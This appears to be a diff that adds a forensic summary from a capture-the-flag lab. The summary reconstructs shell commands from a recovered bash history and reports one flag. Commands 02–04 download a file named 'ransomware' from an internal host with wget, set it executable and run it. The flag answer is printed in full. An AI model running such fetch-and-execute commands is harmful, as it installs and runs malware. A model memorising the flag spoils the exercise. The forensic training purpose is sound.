@@ -1,0 +1,26 @@
+STEP 5 - bash_history.copy Summary
+==================================
+
+File analysed: /mnt/host_work/LAB3_OPERATION_ZODIAC/02_working_copies/bash_history.copy
+Size: 579 bytes
+Printable runs found: 30
+Reconstructed shell commands: 13
+CTF candidates found: 1
+
+Reconstructed commands:
+01. ls
+02. wget http://192.168.1.90/ransomware
+03. chmod 777 ransomware
+04. ./ransomware
+05. cat flag2.txt
+06. cd reports/
+07. cat L00k_th3_history.txt
+08. cat monthly_report.txt
+09. echo "CTF{y0u_w1ll_n3v3r_c4tch_m3}"
+10. wget http://192.168.1.90/ransome.jpg
+11. cat script.sh
+12. cd ..
+13. exit
+
+CTF candidates:
+- CTF{y0u_w1ll_n3v3r_c4tch_m3}
